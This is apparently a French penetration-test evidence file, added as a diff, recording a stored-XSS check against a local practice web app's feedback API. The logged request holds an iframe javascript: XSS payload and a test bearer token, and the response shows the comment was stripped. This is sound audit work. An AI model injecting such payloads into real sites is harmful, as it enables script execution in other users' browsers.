@@ -1,0 +1,36 @@
+--- PREUVE R2 — R2_02_stockage_commentaire_xss
+Date (UTC) : 2026-12-02T18:50:02Z
+Cible        : http://127.0.0.1:3000
+Outil        : script Python (requests)
+Referentiel  : OWASP Top 10 2025 / ASVS / WSTG
+Note         : liste feedbacks: 200, XSS stocke: False
+
+--- REQUETE ---
+POST http://127.0.0.1:3000/api/Feedbacks/ HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNywidXNlcm5hbWUiOiIiLCJlbWFpbCI6ImF1ZGl0ZXVyLmEuZjEzMzEwQGV4YW1wbGUuY29tIiwicGFzc3dvcmQiOiIzNjk4N2RlOTMwZmY5N2I2NjQ2MDhmY2VmMGY1ZmFmYiIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMDIgMTg6NDM6NTMuNzg3ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMDIgMTg6NDM6NTMuNzg3ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NywiaWF0IjoxNzk2MjM3NDAzfQ.bLinQeJmW9CApwTHACHEnOY2mkpv4QMZUg_ueFmIYdklQvf1ZHkXEX-wa-vxY9OyIU4OYQBCBNTnzb9iCVs4jIeQZrp1X4a9nyTKuQ_4jbmZeiwx4KUInMiCVpb-QlHPPpf0x26FgVFj_73qfeSXeNlYfV1464JvvzunKjrfMjY
+Content-Length: 134
+Content-Type: application/json
+
+{"UserId": 27, "comment": "<iframe src=\"javascript:alert(document.domain)\"></iframe>", "rating": 1, "captchaId": 0, "captcha": "67"}
+
+--- REPONSE ---
+HTTP/1.1 201 Created
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Location: /api/Feedbacks/9
+Content-Type: application/json; charset=utf-8
+Content-Length: 150
+ETag: W/"96-+Am4kzzPuvkkWEYi/frB6HqbAa0"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:50:02 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"id":9,"UserId":27,"comment":"","rating":1,"updatedAt":"2026-12-02T18:50:02.788Z","createdAt":"2026-12-02T18:50:02.788Z"}}
